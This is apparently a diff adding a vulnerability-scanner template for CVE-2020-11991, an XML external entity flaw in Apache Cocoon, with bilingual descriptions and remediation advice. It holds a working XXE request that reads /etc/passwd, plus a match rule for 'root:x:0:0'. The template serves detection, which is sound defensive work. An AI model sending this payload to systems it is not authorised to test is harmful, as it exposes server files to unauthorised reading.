@@ -1,0 +1,75 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3120
+CVEId: CVE-2020-11991
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /v2/api/product/manger/getInfo
+    Headers: 'Content-Type: text/xml'
+    PostData: |-
+      <!--?xml version="1.0" ?-->
+      <!DOCTYPE replace [<!ENTITY ent SYSTEM "file:///etc/passwd"> ]>
+      <userInfo>
+      <firstName>John</firstName>
+      <lastName>&ent;</lastName>
+      </userInfo>
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache-Cocoon-XML注入-CVE-2020-11991
+    Description: |-
+      9月11日 Apache 软件基金会发布安全公告，修复了 Apache Cocoon xml外部实体注入漏洞（CVE-2020-11991）。 Apache Cocoon 是一个基于 Spring 框架的围绕分离理念建立的构架，在这种框架下的所有处理都被预先定义好的处理组件线性连接起来，能够将输入和产生的输出按照流水线顺序处理。用户群：Apache Lenya、Daisy CMS、Hippo CMS、Mindquarry等等，Apache Cocoon 通常被作为一个数据抽取、转换、加载工具或者是系统之间传输数据的中转站。CVE-2020-11991 与 StreamGenerator 有关，在使用 StreamGenerator 时，代码将解析用户提供的 xml。攻击者可以使用包括外部系统实体在内的特制 xml 来访问服务器系统上的任何文件。
+      按预期响应特征判定：响应包含特征串「root:x:0:0」即判定。 依据：原文POC（peiqi 脚本以响应含 /bin/bash 判定）：StreamGenerator 解析用户XML，外部实体读取 /etc/passwd 并回显，取白名单文件签名 root:x:0:0。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 禁用 XML 外部实体（DTD/ENTITY）；升级解析库；对 XML 输入做过滤。
+    AffectedProducts: app="Apache-Cocoon"
+  en:
+    Name: Apache XXE
+    Description: |-
+      Judged by expected response signature: "root:x:0:0".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Disable XML external entities (DTD/ENTITY); upgrade the parser library; filter XML input.
+    AffectedProducts: Apache
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2020-11991
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
